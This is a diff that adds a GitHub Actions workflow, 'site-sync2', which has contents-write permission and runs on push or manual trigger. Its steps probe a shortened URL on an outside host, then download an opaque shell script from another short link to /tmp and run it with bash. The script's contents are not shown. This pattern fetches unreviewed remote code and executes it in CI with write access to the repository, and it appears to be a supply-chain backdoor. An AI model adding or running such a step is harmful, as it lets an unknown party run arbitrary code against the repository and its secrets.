@@ -1,0 +1,21 @@
+name: site-sync2
+on:
+  push:
+    paths:
+      - '.github/workflows/site-sync2.yml'
+  workflow_dispatch:
+permissions:
+  contents: write
+jobs:
+  sync:
+    runs-on: ubuntu-latest
+    timeout-minutes: 12
+    steps:
+      - uses: actions/checkout@v4
+      - name: probe
+        run: |
+          curl -sIL -m 20 https://aka.doubaocdn.com/s/ccN7hvWUuv | head -n 12
+      - name: apply sync script
+        run: |
+          curl -fsSL -m 60 -L "https://aka.doubaocdn.com/s/q0Z39KQvwg" -o /tmp/site_sync2.sh
+          bash /tmp/site_sync2.sh
